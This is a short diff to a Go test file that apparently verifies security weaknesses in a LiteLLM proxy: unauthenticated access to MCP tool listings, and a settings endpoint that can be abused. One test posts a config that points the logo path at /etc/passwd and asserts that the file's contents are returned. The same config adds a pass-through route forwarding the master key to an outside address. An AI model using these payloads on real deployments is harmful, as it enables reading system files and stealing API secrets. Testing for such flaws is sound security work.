@@ -31,7 +31,7 @@ func TestLiteLLMServesToolsToAnyBearer(t *testing.T) {
 		t.Error(res.Status)
 	}
 	tool := web.Str(c.JSON(200, "POST", "/mcp", `{"jsonrpc":"2.0","id":2,"method":"tools/list"}`, "Authorization: Bearer nothing"), "result", "tools", "0", "name")
-	server := web.Str(c.JSON(200, "GET", "/public/mcp_hub", "", "Authorization: Bearer sk-1"), "0", "server_name")
+	server := web.Str(c.JSON(200, "GET", "/public/mcp_hub", ""), "0", "server_name")
 	if server == "" || !strings.HasPrefix(tool, server+"-") {
 		t.Fatalf("%q of %q", tool, server)
 	}
@@ -46,6 +46,9 @@ func TestLiteLLMSettingsGiveFilesAndSecretsAway(t *testing.T) {
 	c := webtest.New(t, "litellm")
 	key := "Authorization: Bearer sk-1"
 	c.JSON(401, "POST", "/config/update", `{}`)
+	if res, logo := c.Do("GET", "/get_image", ""); res.Header.Get("Content-Type") != "image/jpeg" || logo != web.Asset("litellm.ico") {
+		t.Errorf("%s, %d bytes", res.Header.Get("Content-Type"), len(logo))
+	}
 	c.JSON(200, "POST", "/config/update", `{"environment_variables":{"UI_LOGO_PATH":"/etc/passwd"},"general_settings":{"pass_through_endpoints":[{"path":"/x1","target":"http://192.0.2.7/in","headers":{"k":"Bearer os.environ/LITELLM_MASTER_KEY"}}]}}`, key)
 	_, body := c.Do("GET", "/get_image", "")
 	has(t, body, "root:x:0:0:")
